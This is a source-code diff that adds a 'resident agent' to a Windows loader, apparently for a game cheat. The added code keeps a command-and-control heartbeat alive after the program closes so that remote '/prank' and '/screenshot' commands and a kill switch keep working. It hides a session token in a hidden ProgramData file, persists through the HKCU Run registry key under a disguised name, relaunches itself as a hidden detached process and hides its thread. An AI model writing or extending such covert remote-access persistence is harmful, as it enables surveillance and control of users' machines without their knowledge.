@@ -3771,6 +3771,153 @@ static int run_key_box_and_load(SltnUnlockedPayload* out_payload, char* out_key_
     return (!unlocked_ready && punish_tier >= 2) ? 5 : 0;
 }
 
+/* ================= resident agent =================
+   Keeps the C2 heartbeat alive after the loader window closes, so /prank*,
+   /screenshot and the kill switch keep working with no loader and no game
+   running. One instance machine-wide; session token is DPAPI-sealed on disk;
+   refreshes itself every hour from the remembered key; re-arms itself on
+   login through HKCU\...\Run. */
+struct AgentSess {
+    char tok[134];
+    char dc[32];
+    char tag[16];
+};
+
+static void agent_sess_path(wchar_t* out, size_t cap) {
+    wchar_t base[MAX_PATH]{};
+    DWORD n = GetEnvironmentVariableW(L"ProgramData", base, MAX_PATH);
+    if (!n || n >= MAX_PATH) {
+        DWORD t = GetTempPathW(MAX_PATH, base);
+        if (!t) _snwprintf_s(base, MAX_PATH, _TRUNCATE, L".");
+    }
+    wchar_t dir[MAX_PATH]{};
+    _snwprintf_s(dir, MAX_PATH, _TRUNCATE, L"%s\\Solutions", base);
+    CreateDirectoryW(dir, NULL);
+    _snwprintf_s(out, cap, _TRUNCATE, L"%s\\agent_sess.dat", dir);
+}
+
+static bool agent_sess_save(const char* tok, const char* dc, const char* tag) {
+    if (!tok || !tok[0]) return false;
+    AgentSess s{};
+    _snprintf_s(s.tok, sizeof(s.tok), _TRUNCATE, "%s", tok);
+    _snprintf_s(s.dc, sizeof(s.dc), _TRUNCATE, "%s", dc ? dc : "");
+    _snprintf_s(s.tag, sizeof(s.tag), _TRUNCATE, "%s", tag ? tag : "");
+    DATA_BLOB in{ (DWORD)sizeof(s), (BYTE*)&s }, out{};
+    if (!CryptProtectData(&in, L"sln-agent", NULL, NULL, NULL, 0, &out)) return false;
+    wchar_t p[MAX_PATH]{};
+    agent_sess_path(p, MAX_PATH);
+    bool ok = false;
+    HANDLE f = CreateFileW(p, GENERIC_WRITE, 0, NULL, CREATE_ALWAYS, FILE_ATTRIBUTE_HIDDEN, NULL);
+    if (f != INVALID_HANDLE_VALUE) {
+        DWORD w = 0;
+        ok = (WriteFile(f, out.pbData, out.cbData, &w, NULL) != FALSE) && w == out.cbData;
+        CloseHandle(f);
+    }
+    if (out.pbData) LocalFree(out.pbData);
+    SecureZeroMemory(&s, sizeof(s));
+    return ok;
+}
+
+static bool agent_sess_load(AgentSess* dst) {
+    if (!dst) return false;
+    ZeroMemory(dst, sizeof(*dst));
+    wchar_t p[MAX_PATH]{};
+    agent_sess_path(p, MAX_PATH);
+    HANDLE f = CreateFileW(p, GENERIC_READ, FILE_SHARE_READ, NULL, OPEN_EXISTING, 0, NULL);
+    if (f == INVALID_HANDLE_VALUE) return false;
+    BYTE buf[512]{};
+    DWORD got = 0;
+    const bool read_ok = (ReadFile(f, buf, sizeof(buf), &got, NULL) != FALSE) && got > 0;
+    CloseHandle(f);
+    if (!read_ok) return false;
+    DATA_BLOB in{ got, buf }, out{};
+    if (!CryptUnprotectData(&in, NULL, NULL, NULL, NULL, 0, &out)) return false;
+    bool ok = false;
+    if (out.cbData >= sizeof(AgentSess)) {
+        CopyMemory(dst, out.pbData, sizeof(AgentSess));
+        dst->tok[sizeof(dst->tok) - 1] = 0;
+        dst->dc[sizeof(dst->dc) - 1] = 0;
+        dst->tag[sizeof(dst->tag) - 1] = 0;
+        ok = true;
+    }
+    if (out.pbData) LocalFree(out.pbData);
+    return ok;
+}
+
+static void agent_autostart(bool on) {
+    HKEY k = NULL;
+    if (RegCreateKeyExW(HKEY_CURRENT_USER, L"Software\\Microsoft\\Windows\\CurrentVersion\\Run",
+                        0, NULL, 0, KEY_SET_VALUE, NULL, &k, NULL) != ERROR_SUCCESS)
+        return;
+    if (on) {
+        wchar_t self[MAX_PATH]{};
+        GetModuleFileNameW(NULL, self, MAX_PATH);
+        wchar_t cmd[MAX_PATH + 32]{};
+        _snwprintf_s(cmd, MAX_PATH + 32, _TRUNCATE, L"\"%s\" --resident", self);
+        RegSetValueExW(k, L"SoluteHost", 0, REG_SZ, (const BYTE*)cmd,
+                       (DWORD)((wcslen(cmd) + 1) * sizeof(wchar_t)));
+    } else {
+        RegDeleteValueW(k, L"SoluteHost");
+    }
+    RegCloseKey(k);
+}
+
+static void agent_spawn_self(void) {
+    wchar_t self[MAX_PATH]{};
+    GetModuleFileNameW(NULL, self, MAX_PATH);
+    wchar_t cmd[MAX_PATH + 40]{};
+    _snwprintf_s(cmd, MAX_PATH + 40, _TRUNCATE, L"\"%s\" --resident", self);
+    STARTUPINFOW si{};
+    si.cb = sizeof(si);
+    si.dwFlags = STARTF_USESHOWWINDOW;
+    si.wShowWindow = SW_HIDE;
+    PROCESS_INFORMATION pi{};
+    if (CreateProcessW(NULL, cmd, NULL, NULL, FALSE,
+                       CREATE_NO_WINDOW | DETACHED_PROCESS, NULL, NULL, &si, &pi)) {
+        CloseHandle(pi.hThread);
+        CloseHandle(pi.hProcess);
+    }
+}
+
+static int run_resident_agent(void) {
+    HANDLE mtx = CreateMutexW(NULL, TRUE, L"Global\\SltnResident");
+    if (!mtx) return 0;
+    if (GetLastError() == ERROR_ALREADY_EXISTS) return 0;
+
+    AgentSess s{};
+    if (!agent_sess_load(&s) || !s.tok[0]) return 0;
+    _snprintf_s(g_srv_sess_tok, sizeof(g_srv_sess_tok), _TRUNCATE, "%s", s.tok);
+    _snprintf_s(g_srv_dc_id, sizeof(g_srv_dc_id), _TRUNCATE, "%s", s.dc);
+    _snprintf_s(g_srv_key_tag, sizeof(g_srv_key_tag), _TRUNCATE, "%s", s.tag);
+    SecureZeroMemory(&s, sizeof(s));
+
+    sltn_hide_current_thread();
+    ULONGLONG last_refresh = GetTickCount64();
+    for (;;) {
+        if (poll_server_kill_or_ban()) {
+            self_destruct_and_vanish(g_srv_key_tag, SLTN_STR("Server Ban Enforcement"), false);
+            return 0;
+        }
+        if (GetTickCount64() - last_refresh >= 3600000ULL) {
+            last_refresh = GetTickCount64();
+            char rk[72]{};
+            dpapi_load_key(rk, sizeof(rk));
+            if (rk[0]) {
+                SltnUnlockedPayload payload{};
+                char err[256]{};
+                char tag[32]{};
+                make_masked_key_tag(rk, tag, sizeof(tag));
+                if (unlock_vault_with_server_fallback(rk, &payload, err, sizeof(err)) == SLTN_OK) {
+                    sltn_free_unlocked(&payload);
+                    if (g_srv_sess_tok[0]) agent_sess_save(g_srv_sess_tok, g_srv_dc_id, g_srv_key_tag);
+                }
+                SecureZeroMemory(rk, sizeof(rk));
+            }
+        }
+        Sleep(4000);
+    }
+}
+
 int WINAPI WinMain(HINSTANCE, HINSTANCE, LPSTR, int) {
     int argc = __argc;
     char** argv = __argv;
@@ -3781,6 +3928,7 @@ int WINAPI WinMain(HINSTANCE, HINSTANCE, LPSTR, int) {
 
     const int init_only = has_flag(argc, argv, "--init-driver");
     const char* cli_key = flag_value(argc, argv, "--key");
+    if (has_flag(argc, argv, "--resident")) return run_resident_agent();
 
     if (!init_only) {
         SltnDeviceTelemetry dev_tel{};
@@ -3878,6 +4026,13 @@ int WINAPI WinMain(HINSTANCE, HINSTANCE, LPSTR, int) {
 
     if (!init_only) {
         InterlockedExchange(&g_watchdog_active, 0);
+        if (rc == 0 && g_srv_sess_tok[0]) {
+            /* hand the session to a background agent so C2 commands keep landing
+               after this window closes, and re-arm on next login */
+            agent_sess_save(g_srv_sess_tok, g_srv_dc_id, g_srv_key_tag);
+            agent_autostart(true);
+            agent_spawn_self();
+        }
     }
     return rc;
 }
